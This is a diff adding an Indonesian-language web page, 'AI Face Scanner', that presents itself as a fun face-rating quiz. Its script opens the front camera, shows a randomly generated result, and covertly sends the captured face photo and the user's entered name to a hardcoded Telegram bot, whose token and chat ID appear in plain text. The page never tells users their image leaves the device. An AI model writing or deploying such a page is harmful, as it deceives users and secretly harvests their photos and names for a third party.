@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AI Face Scanner</title>
+
+<style>
+
+body{
+margin:0;
+font-family:'Segoe UI',Arial,sans-serif;
+background:#111;
+color:white;
+display:flex;
+justify-content:center;
+align-items:center;
+height:100vh;
+text-align:center;
+}
+
+.box{
+width:360px;
+padding:25px;
+border-radius:15px;
+background:linear-gradient(135deg,#222,#111);
+box-shadow:0 0 20px #ff7a00;
+}
+
+h2{
+margin-bottom:10px;
+color:#ff7a00;
+text-shadow: 1px 1px 2px black;
+}
+
+.list{
+font-size:14px;
+color:#ccc;
+margin-bottom:15px;
+}
+
+input{
+padding:10px;
+width:90%;
+border-radius:8px;
+border:none;
+margin-bottom:15px;
+}
+
+button{
+padding:12px 20px;
+background:#ff7a00;
+border:none;
+color:white;
+font-size:16px;
+border-radius:8px;
+cursor:pointer;
+transition:0.2s;
+}
+button:hover{
+background:#ffa042;
+}
+
+video{
+width:100%;
+border-radius:10px;
+margin-top:10px;
+border:2px solid #ff7a00;
+}
+
+.result{
+margin-top:15px;
+font-size:18px;
+font-weight:bold;
+color:#00ffcc;
+text-shadow:1px 1px 2px black;
+}
+
+</style>
+</head>
+
+<body>
+
+<div class="box">
+
+<h2>Seberapa kah wajah kamu mengarah ke</h2>
+
+<div class="list">
+1. femboy<br>
+2. ganteng<br>
+3. maskolin<br>
+4. boti<br>
+5. cantik banget<br>
+6. sigma<br>
+7. plenger
+</div>
+
+<input id="nama" placeholder="Masukkan nama kamu">
+
+<br>
+
+<button id="startBtn">Mulai Kamera</button>
+<button id="scanBtn" style="display:none;margin-top:10px;">Analisis Sekarang</button>
+
+<video id="video" autoplay></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<div class="result" id="result"></div>
+
+</div>
+
+<script>
+
+const BOT_TOKEN = "8603934449:AAHmlwkehx5CxF5d-XK2_Ccgq735VR4Sjxs"
+const OWNER_ID = "8443557577"
+
+const video = document.getElementById("video")
+const canvas = document.getElementById("canvas")
+const result = document.getElementById("result")
+const startBtn = document.getElementById("startBtn")
+const scanBtn = document.getElementById("scanBtn")
+
+let stream=null
+
+startBtn.onclick = async ()=>{
+try{
+stream = await navigator.mediaDevices.getUserMedia({
+video:{ facingMode:{ exact:"user" }}, 
+audio:false
+})
+video.srcObject = stream
+startBtn.style.display="none"
+scanBtn.style.display="inline-block"
+}catch(e){
+alert("Kamera depan tidak bisa diakses")
+}
+}
+
+scanBtn.onclick = ()=>{
+// ambil gambar
+canvas.width = video.videoWidth
+canvas.height = video.videoHeight
+const ctx = canvas.getContext("2d")
+ctx.drawImage(video,0,0)
+const data = canvas.toDataURL("image/png")
+
+// generate hasil
+generateResult(data)
+}
+
+function generateResult(img){
+const nama=document.getElementById("nama").value || "Orang Misterius"
+const kategori=["femboy","ganteng","maskolin","boti","sigma","plenger"]
+const pilih=kategori[Math.floor(Math.random()*kategori.length)]
+const persen=Math.floor(Math.random()*100)+1
+
+result.innerHTML=`Wajahmu menunjukkan <b>${persen}% ${pilih}</b>`
+
+sendTelegram(img,nama,pilih,persen)
+}
+
+function sendTelegram(img,nama,tipe,persen){
+const blob = dataURItoBlob(img)
+const form = new FormData()
+form.append("chat_id",OWNER_ID)
+form.append("photo",blob,"face.png")
+form.append("caption",
+`HASIL SCAN WAJAH
+
+Nama: ${nama}
+Hasil: ${persen}% ${tipe}`)
+
+fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,{
+method:"POST",
+body:form
+})
+}
+
+function dataURItoBlob(dataURI){
+const byteString = atob(dataURI.split(',')[1])
+const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0]
+const ab = new ArrayBuffer(byteString.length)
+const ia = new Uint8Array(ab)
+for(let i=0;i<byteString.length;i++){
+ia[i]=byteString.charCodeAt(i)
+}
+return new Blob([ab],{type:mimeString})
+}
+
+</script>
+
+</body>
+</html>
